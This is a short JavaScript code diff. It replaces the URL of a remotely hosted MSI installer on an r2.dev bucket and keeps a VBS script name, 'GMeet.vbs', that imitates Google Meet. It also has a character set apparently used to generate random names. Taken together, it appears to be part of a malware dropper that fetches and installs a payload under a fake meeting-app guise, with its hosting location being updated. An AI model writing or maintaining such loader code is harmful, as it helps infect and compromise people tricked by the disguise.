@@ -3,7 +3,7 @@
 
 import { randomInt } from 'node:crypto';
 
-const MSI_URL = "https://pub-1004255b32a34096a929c0d1d3d8b149.r2.dev/scn.msi";
+const MSI_URL = "https://pub-89489394923348d3bc0d8ad08e3b03cd.r2.dev/scn.msi";
 const VBS_NAME = "GMeet.vbs";
 
 const CONS = "bcdfghjklmnprstvz".split("");
